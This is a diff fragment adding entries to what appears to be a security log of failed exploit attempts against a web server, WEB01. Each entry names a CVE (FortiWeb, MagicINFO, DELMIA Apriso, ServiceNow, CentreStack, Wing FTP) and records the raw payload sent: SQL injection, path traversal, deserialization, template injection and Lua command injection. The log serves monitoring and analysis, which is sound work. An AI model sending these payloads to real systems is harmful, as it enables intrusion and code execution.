+   "address": "203.0.113.41",
+   "account": "",
+   "text": "tried the weakness Fortinet FortiWeb - SQL Injection (CVE-2025-25257) at port 80 of WEB01 (10.10.20.10); the server answered 404: there is no such page",
+   "number": 98,
+   "member": "",
+   "group": "",
+   "message": "GET /api/fabric/device/status at 10.10.20.10 Authorization: Bearer AAAAAA'or'1'='1"
+  },
+  {
+   "time": "2027-01-21 06:15:05",
+   "address": "203.0.113.41",
+   "account": "",
+   "text": "tried the weakness Samsung MagicINFO 9 Server 21.1050.0 - Remote Code Execution (CVE-2024-7399) at port 80 of WEB01 (10.10.20.10); the server answered 404: there is no such page",
+   "number": 99,
+   "member": "",
+   "group": "",
+   "message": "POST /MagicInfo/servlet/SWUpdateFileUploader?fileName=./../../../../../../server/Niwqwf.html&deviceType=MtzBQk&deviceModelName=rqLCsN&swVer=475 at 10.10.20.10"
+  },
+  {
+   "time": "2027-01-21 06:15:05",
+   "address": "203.0.113.41",
+   "account": "",
+   "text": "tried the weakness Samsung MagicINFO 9 Server - File Upload & Remote Code Execution (CVE-2025-4632) at port 80 of WEB01 (10.10.20.10); the server answered 404: there is no such page",
+   "number": 100,
+   "member": "",
+   "group": "",
+   "message": "POST /MagicInfo/servlet/SWUpdateFileUploader?fileName=./../../../../../../server/Niwqwf.html&deviceType=MtzBQk&deviceModelName=rqLCsN&swVer=475 at 10.10.20.10"
+  },
+  {
+   "time": "2027-01-21 06:15:05",
+   "address": "203.0.113.41",
+   "account": "",
+   "text": "tried the weakness Dassault Systèmes DELMIA Apriso (up to 2025) - Insecure Deserialization (CVE-2025-5086) at port 80 of WEB01 (10.10.20.10); the server answered 404: there is no such page",
+   "number": 101,
+   "member": "",
+   "group": "",
+   "message": "POST /apriso/WebServices/FlexNetOperationsService.svc/Invoke at 10.10.20.10 in the body: 1bf3856ad364e35</a:targetTypeAssembly><a:targetTypeName z:Id=\"13\">System.Windows.Markup.XamlReader</a:targetTypeName><a:type z:Id=\"14\">System.Func`2[[System.Str"
+  },
+  {
+   "time": "2027-01-21 06:15:05",
+   "address": "203.0.113.41",
+   "account": "",
+   "text": "tried the weakness ServiceNow UI Macros - Template Injection (CVE-2024-4879) at port 80 of WEB01 (10.10.20.10); the server answered 404: there is no such page",
+   "number": 102,
+   "member": "",
+   "group": "",
+   "message": "GET /login.do?jvar_page_title=<style><j:jelly%20xmlns:j=\"jelly\"%20xmlns:g=%27glide%27><g:evaluate>gs.addErrorMessage(1337*1337);</g:evaluate></j:jelly></style> at 10.10.20.10"
+  },
+  {
+   "time": "2027-01-21 06:15:05",
+   "address": "203.0.113.41",
+   "account": "",
+   "text": "tried the weakness Gladinet CentreStack & Triofox - Hardcoded Credentials (CVE-2025-14611) at port 80 of WEB01 (10.10.20.10); the server answered 404: there is no such page",
+   "number": 103,
+   "member": "",
+   "group": "",
+   "message": "GET /storage/filesvr.dn?t=vghpI7EToZUDIZDdprSubL3mTZ2:aCLI:8Zra5AOPvX4TEEXlZiueqNysfRx7Dsd3P5l6eiYyDiG8Lvm0o41m|GbA|RIwrK0WT6jLb:ulpCaAEZ7n1cnc6XQR3EtoADI at 10.10.20.10"
+  },
+  {
+   "time": "2027-01-21 06:15:05",
+   "address": "203.0.113.41",
+   "account": "",
+   "text": "tried the weakness Wing FTP Server <= 7.4.3 - Remote Code Execution (CVE-2025-47812) at port 80 of WEB01 (10.10.20.10); the server answered 404: there is no such page",
+   "number": 104,
+   "member": "",
+   "group": "",
+   "message": "POST /loginok.html at 10.10.20.10 in the body: username=anonymous%00]]%0dlocal+h+%3d+io.popen(\"echo CVE-2025-47812\")%0dlocal+r+%3d+h%3aread(\"*a\")%0d"
+  }
+ ]
+}
